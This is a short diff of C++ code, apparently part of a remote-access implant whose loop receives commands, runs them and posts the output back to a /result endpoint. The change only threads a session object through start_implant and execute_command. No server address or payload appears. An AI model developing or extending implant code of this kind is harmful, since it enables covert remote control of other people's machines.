@@ -102,8 +102,8 @@ std::string build_result_body(const std::string& command_id,
 
 }  // namespace
 
-void start_implant() {
-	std::string session_token;
+void start_implant(Session& session) {
+    std::string session_token;
 	std::string pending_result;   // corps de /result a envoyer au tour suivant
 	int failures = 0;
 	int fast_empty_replies = 0;
@@ -201,7 +201,7 @@ void start_implant() {
 
 		if (!command->empty()) {
 			log_line("commande executee : " + *command);
-			std::string output = execute_command(*command);
+			std::string output = execute_command(session, *command);
 			if (output.empty()) {
 				output = "(pas de sortie)";
 			}
